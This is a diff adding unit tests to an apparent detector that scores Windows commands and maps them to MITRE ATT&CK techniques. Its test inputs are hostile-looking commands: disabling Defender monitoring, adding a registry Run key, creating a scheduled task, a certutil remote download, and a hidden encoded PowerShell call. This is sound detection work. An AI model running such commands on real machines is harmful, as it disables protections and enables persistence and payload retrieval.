@@ -34,3 +34,30 @@ def test_multiple_signals_are_preserved():
     result = analyze_command("powershell.exe -w hidden -EncodedCommand AAAA")
     assert result["verdict"] == "HIGH"
     assert len(result["indicators"]) >= 2
+
+
+
+def test_defender_realtime_protection_tampering_is_critical():
+    result = analyze_command("Set-MpPreference -DisableRealtimeMonitoring $true")
+    assert result["verdict"] == "CRITICAL"
+    assert result["mitre"] == "T1562.001"
+
+
+def test_registry_run_key_persistence_is_detected():
+    result = analyze_command(
+        'reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Updater'
+    )
+    assert result["verdict"] == "HIGH"
+    assert result["mitre"] == "T1547.001"
+
+
+def test_scheduled_task_creation_is_detected():
+    result = analyze_command("schtasks.exe /create /sc minute /tn LabTask /tr notepad.exe")
+    assert result["verdict"] == "HIGH"
+    assert result["mitre"] == "T1053.005"
+
+
+def test_certutil_remote_retrieval_is_detected():
+    result = analyze_command("certutil.exe -urlcache -split -f https://example.invalid/sample")
+    assert result["verdict"] == "HIGH"
+    assert result["mitre"] == "T1105"
